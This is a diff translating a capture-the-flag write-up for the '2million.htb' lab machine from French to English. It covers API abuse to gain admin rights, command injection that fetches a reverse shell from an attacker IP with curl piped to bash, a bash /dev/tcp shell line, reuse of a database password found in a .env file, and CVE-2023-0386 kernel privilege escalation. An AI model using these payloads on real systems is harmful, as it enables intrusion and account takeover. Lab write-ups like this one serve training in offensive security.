@@ -34,21 +34,21 @@ layout:
 * Privilege Escalation via Kernel Exploitation (CVE-2023-0386) - OverlayFS Vulnerability
 {% endhint %}
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (3013).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (3014).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 10.10.11.221 -oG allPorts
@@ -56,9 +56,9 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 10.10.11.221 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (3015).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port version scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 2million.htb-oN targeted
@@ -70,7 +70,7 @@ nmap -sCV -p22,80 2million.htb-oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (3018).png" alt=""><figcaption></figcaption></figure>
 
-#### Découverte de ressources avec Gobuster
+#### Resource discovery with Gobuster
 
 ```bash
 gobuster dir -u http://2million.htb/ \
@@ -80,16 +80,16 @@ gobuster dir -u http://2million.htb/ \
 
 <figure><img src="../../../.gitbook/assets/image (3020).png" alt=""><figcaption></figcaption></figure>
 
-#### Découverte du fichier `inviteapi.min.js`
+#### Discovery of the `inviteapi.min.js` file
 
-Ce fichier JavaScript est fortement obfusqué à l’aide de la technique classique `eval(function(p,a,c,k,e,d){...})`. Après déobfuscation, deux fonctions intéressantes apparaissent :
+This JavaScript file is heavily obfuscated using the classic `eval(function(p,a,c,k,e,d){...})` technique. After deobfuscation, two interesting functions appear:
 
-* `verifyInviteCode(code)` : envoie un code d'invitation à `/api/v1/invite/verify`
-* `makeInviteCode()` : fait une requête à `/api/v1/invite/how/to/generate`
+* `verifyInviteCode(code)`: sends an invitation code to `/api/v1/invite/verify`
+* `makeInviteCode()`: makes a request to `/api/v1/invite/how/to/generate`
 
 <figure><img src="../../../.gitbook/assets/image (3021).png" alt=""><figcaption></figcaption></figure>
 
-## Exploitation de l’API – Génération d’un code d’invitation
+## Exploiting the API – Generating an invitation code
 
 #### Appel initial :
 
@@ -99,11 +99,11 @@ curl -X POST \
      http://2million.htb/api/v1/invite/how/to/generate
 ```
 
-Réponse
+Answer
 
 > {"0":200,"success":1,"data":{"data":"Va beqre gb trarengr gur vaivgr pbqr, znxr n CBFG erdhrfg gb /ncv/i1/vaivgr/trarengr","enctype":"ROT13"},"hint":"Data is encrypted ... We should probbably check the encryption type in order to decrypt it..."}#
 
-#### Déchiffrement ROT13 → nouvelle URL :
+#### ROT13 decryption → new URL:
 
 {% embed url="https://rot13.com/" %}
 
@@ -111,7 +111,7 @@ Réponse
 
 In order to generate the invite code, make a POST request to /api/v1/invite/generate
 
-#### Requête :
+#### Request:
 
 ```bash
 curl -X POST \
@@ -121,11 +121,11 @@ curl -X POST \
 
 <figure><img src="../../../.gitbook/assets/image (3023).png" alt=""><figcaption></figcaption></figure>
 
-Réponse (base64) :
+Response (base64):
 
 * V1VPSUYtTEs2OFgtSFVHVFctRE9YMVM=
 
-Décodage :
+Decoding:
 
 ```bash
 echo "V1VPSUYtTEs2OFgtSFVHVFctRE9YMVM=" | base64 -d; echo
@@ -133,7 +133,7 @@ echo "V1VPSUYtTEs2OFgtSFVHVFctRE9YMVM=" | base64 -d; echo
 
 WUOIF-LK68X-HUGTW-DOX1S
 
-Nous utilisons ce code pour créer un compte sur le site.
+We use this code to create an account on the site.
 
 <figure><img src="../../../.gitbook/assets/image (3024).png" alt=""><figcaption></figcaption></figure>
 
@@ -149,7 +149,7 @@ En visitant `/api`, on observe les routes disponibles
 
 <figure><img src="../../../.gitbook/assets/image (3027).png" alt=""><figcaption></figcaption></figure>
 
-#### Tentative de génération de config VPN (échec initial)
+#### Attempting to generate VPN config (initial failure)
 
 ```bash
 curl -v -X POST \
@@ -158,7 +158,7 @@ curl -v -X POST \
      http://2million.htb/api/v1/admin/vpn/generate
 ```
 
-Réponse : non autorisé.
+Answer: Not allowed.
 
 <figure><img src="../../../.gitbook/assets/image (458).png" alt=""><figcaption></figcaption></figure>
 
@@ -166,7 +166,7 @@ Réponse : non autorisé.
 
 <figure><img src="../../../.gitbook/assets/image (459).png" alt=""><figcaption></figcaption></figure>
 
-Nous testons la modification des paramètres utilisateur avec la route :
+We test changing user settings with the route:
 
 ```bash
 curl -X PUT \
@@ -193,13 +193,13 @@ curl -X PUT \
      http://2million.htb/api/v1/admin/settings/update -d '{"email": "jordan@jordan.com", "is_admin": 1}'
 ```
 
-> Réponse :
+> Answer:
 >
 > {"id":15,"username":"Jordan","is\_admin":1}
 
 <figure><img src="../../../.gitbook/assets/image (460).png" alt=""><figcaption></figcaption></figure>
 
-#### Vérification de notre statut admin
+#### Checking our admin status
 
 ```bash
 curl -s -X GET \
@@ -213,7 +213,7 @@ curl -s -X GET \
 
 <figure><img src="../../../.gitbook/assets/image (461).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### RCE via Injection de Commande
+### RCE via Command Injection
 
 ```bash
 curl -s -X POST \
@@ -224,7 +224,7 @@ curl -s -X POST \
 
 <figure><img src="../../../.gitbook/assets/image (462).png" alt=""><figcaption></figcaption></figure>
 
-Tentative d’injection de commande dans le champ `username` :
+Attempt to inject command into field `username`:
 
 ```bash
 curl -s -X POST \
@@ -237,20 +237,20 @@ curl -s -X POST \
 
 #### Reverse Shell
 
-1. **Serveur de fichiers**
+1. **File server**
 
 ```bash
 echo 'bash -i >& /dev/tcp/10.10.14.88/443 0>&1' > index.html
 python3 -m http.server 80
 ```
 
-2. **Netcat en écoute**
+2. **Netcat listening**
 
 ```bash
 nc -nvlp 443
 ```
 
-3. **Envoi de la commande**
+3. **Sending the order**
 
 ```bash
 curl -s -X POST \
@@ -259,15 +259,15 @@ curl -s -X POST \
      http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan;curl http://10.10.14.88 | bash"}'    
 ```
 
-Nous obtenons un shell inversé
+We get a reverse shell
 
 <figure><img src="../../../.gitbook/assets/image (464).png" alt=""><figcaption></figcaption></figure>
 
-## Escalade de privilèges
+## Privilege escalation
 
-#### Découverte de fichiers sensibles
+#### Discovery of sensitive files
 
-En fouillant les fichiers accessibles depuis notre shell, nous découvrons un fichier `.env` caché contenant des identifiants pour la base de données :
+By searching the files accessible from our shell, we discover a hidden `.env` file containing credentials for the database:
 
 ```bash
 DATABASE=htb_prod
@@ -277,25 +277,25 @@ PASSWORD=SuperDuperPass123
 
 <figure><img src="../../../.gitbook/assets/image (465).png" alt=""><figcaption></figcaption></figure>
 
-Nous repérons également la présence d’un second utilisateur nommé `admin`.
+We also notice the presence of a second user named `admin`.
 
 <figure><img src="../../../.gitbook/assets/image (466).png" alt=""><figcaption></figcaption></figure>
 
-#### Réutilisation de mot de passe
+#### Password reuse
 
-En testant les identifiants découverts, nous constatons que l’utilisateur système `admin` utilise le **même mot de passe** que celui de la base de données.
+By testing the discovered credentials, we see that the system user `admin` is using the **same password** as the database password.
 
 ### Flag user.txt :)
 
 <figure><img src="../../../.gitbook/assets/image (467).png" alt=""><figcaption></figcaption></figure>
 
-Cette mauvaise pratique nous permet d’obtenir une **connexion SSH** :
+This bad practice allows us to obtain an **SSH connection**:
 
-#### Courriel système
+#### System Email
 
 <figure><img src="../../../.gitbook/assets/image (470).png" alt=""><figcaption></figcaption></figure>
 
-À la connexion, un message nous informe de la présence d’un **nouveau mail**. En le lisant, on obtient une information cruciale :
+À la connexion, un message nous informe de la présence d’un **nouveau mail**. By reading it, we obtain crucial information:
 
 > Hey admin,
 >
@@ -303,18 +303,18 @@ Cette mauvaise pratique nous permet d’obtenir une **connexion SSH** :
 
 <figure><img src="../../../.gitbook/assets/image (471).png" alt=""><figcaption></figcaption></figure>
 
-Ce message nous met sur la piste d’une **vulnérabilité connue dans OverlayFS** :\
-**CVE-2023-0386** – une faille d’escalade de privilèges locale dans le noyau Linux.
+This message puts us on the trail of a **known vulnerability in OverlayFS**:\
+**CVE-2023-0386** – a local privilege escalation vulnerability in the Linux kernel.
 
 ## Exploitation de CVE-2023-0386 – OverlayFS Privilege Escalation
 
-> OverlayFS permet de superposer des systèmes de fichiers. Dans certaines versions du noyau Linux, une mauvaise gestion des capacités permet à un utilisateur non privilégié d’exécuter du code avec les **droits root**.
+> OverlayFS allows you to overlay file systems. In some versions of the Linux kernel, poor capacity management allows an unprivileged user to execute code with **root rights**.
 
 {% embed url="https://github.com/puckiestyle/CVE-2023-0386" %}
 
-**Étapes d’exploitation**
+**Operating steps**
 
-1. **Cloner l’exploit** depuis notre machine locale :
+1. **Clone the exploit** from our local machine:
 
 ```bash
 git clone https://github.com/puckiestyle/CVE-2023-0386
@@ -322,13 +322,13 @@ cd CVE-2023-0386
 make all
 ```
 
-2. **Transférer les fichiers** compilés vers la machine cible (`scp`, `python -m http.server`, etc.).
+2. **Transfer the compiled files** to the target machine (`scp`, `python -m http.server`, etc.).
 
 <figure><img src="../../../.gitbook/assets/image (472).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (473).png" alt=""><figcaption></figcaption></figure>
 
-2. **Sur la machine cible**, exécuter dans **deux terminaux** :
+2. **On the target machine**, run in **two terminals**:
 
 * Terminal A :
 
@@ -342,7 +342,7 @@ make all
 ./exp
 ```
 
-Si tout se passe bien, nous obtenons un shell **root**
+If all goes well, we get a **root** shell
 
 <figure><img src="../../../.gitbook/assets/image (474).png" alt=""><figcaption></figcaption></figure>
 
